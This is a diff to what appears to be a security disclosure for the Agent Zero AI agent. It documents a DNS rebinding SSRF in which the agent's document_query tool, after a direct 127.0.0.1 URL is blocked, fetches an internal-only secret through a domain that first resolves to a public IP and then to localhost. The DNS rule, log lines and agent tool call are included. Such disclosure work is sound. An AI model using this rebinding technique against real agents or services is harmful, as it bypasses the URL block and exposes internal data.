@@ -36,7 +36,7 @@ Target URL: http://poc1797743663.rebind.test:18080/secret
 Local DNS: 127.0.0.1:53 (WLAN DNS temporarily 127.0.0.1; non-rebind domains forwarded)
 Rule: *.rebind.test   A query #1 -> 93.184.216.34 (public)
                       A query #2+ -> 127.0.0.1 (internal)
-Internal target: http://127.0.0.1:18080/secret -> text/plain F11_INTERNAL_SECRET_OK
+Internal target: http://127.0.0.1:18080/secret -> text/plain INTERNAL_SECRET_OK
 Control: direct http://127.0.0.1:18080/secret
 ```
 
@@ -48,9 +48,9 @@ Control: direct http://127.0.0.1:18080/secret
 13:14:35 A poc1797743663.rebind.test #1 -> 93.184.216.34 from 127.0.0.1
 13:14:35 A poc1797743663.rebind.test #2 -> 127.0.0.1 from 127.0.0.1
 
-[Local Agent Zero chat log (ctxf11)]
+[Local Agent Zero chat log (ctx_poc)]
 agent: {"thoughts": ["testing"], "headline": "testing", "tool_name": "document_query", "tool_args": {"document": "http://poc1797743663.rebind.test:18080/secret"}}
-document_query | Reading: secret | F11_INTERNAL_SECRET_OK
+document_query | Reading: secret | INTERNAL_SECRET_OK
 ```
 
 ![local DNS rebinding SSRF proof — direct 127.0.0.1 URL blocked; DNS #1 93.184.216.34 -> #2 127.0.0.1; local Agent Zero document_query returned internal secret](https://github.com/chunliunai/picx-images-hosting/raw/master/screenshot-2026-12-20-az-local-ssrf.png)
